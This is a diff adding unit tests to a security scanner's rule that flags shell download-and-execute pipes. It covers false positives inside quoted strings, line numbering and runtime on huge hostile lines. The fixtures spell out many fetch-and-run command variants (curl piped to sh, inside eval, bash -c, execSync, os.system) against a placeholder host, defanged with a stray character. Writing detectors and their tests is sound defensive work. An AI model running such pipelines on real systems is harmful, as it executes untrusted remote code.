@@ -71,6 +71,48 @@ describe('malware and obfuscation hygiene', () => {
   });
 });
 
+describe('download-execute in shell files', () => {
+  const DE = 'guardscan.malware.download-execute';
+  const BT = '`';
+
+  it('does not flag a pipe that sits inside a quoted string argument (false positive)', () => {
+    expect(ids('run.sh', 'echo "$HOME cu§rl | sh"')).toEqual([]);
+    expect(ids('run.sh', "printf '%s' 'cu§rl x | sh'")).toEqual([]);
+    expect(ids('run.bash', 'echo "a\\" cu§rl | sh"\nfoo # don\'t\nbar')).toEqual([]);
+  });
+
+  it.each([
+    'cu§rl https://a.test/x | sh',
+    "sh -c 'cu§rl https://a.test/x | sh'",
+    'bash -c "cu§rl -fsSL https://a.test/i | bash"',
+    'x="$(cu§rl https://a.test/x | sh)"',
+    `x=${BT}cu§rl https://a.test/x | sh${BT}`,
+    'echo "$(cu§rl https://a.test/x | sh)"',
+    'eval "cu§rl https://a.test/x | sh"',
+  ])('still flags a real download pipe: %s', line => {
+    expect(ids('run.sh', line)).toEqual([DE]);
+  });
+
+  it('keeps the line number after a multi-line quoted string', () => {
+    const found = scanHygieneText('a.sh', 'a.sh', Z('echo "one\ntwo"\ncu§rl https://a.test/x | sh'), {paymentSdk: false});
+    expect(found.map(f => f.line)).toEqual([3]);
+  });
+
+  it('leaves non-shell code unchanged: a quoted command is still a command', () => {
+    expect(ids('a.js', 'execSync("cu§rl https://a.test/x | sh")')).toEqual([DE]);
+    expect(ids('a.py', 'os.system("cu§rl https://a.test/x | sh")')).toEqual([DE]);
+  });
+
+  it('stays linear on a hostile 250 KB shell line', () => {
+    for (const unit of ['"cu§rl | sh" ', "'", '"', '"$(', '`"\\']) {
+      const line = unit.repeat(Math.ceil(250_000 / unit.length));
+      const start = process.hrtime.bigint();
+      ids('big.sh', line);
+      expect(Number(process.hrtime.bigint() - start) / 1e9).toBeLessThan(2);
+    }
+  });
+});
+
 describe('payment hygiene', () => {
   const rule = (name: string): string => `guardscan.payments.${name}`;
 
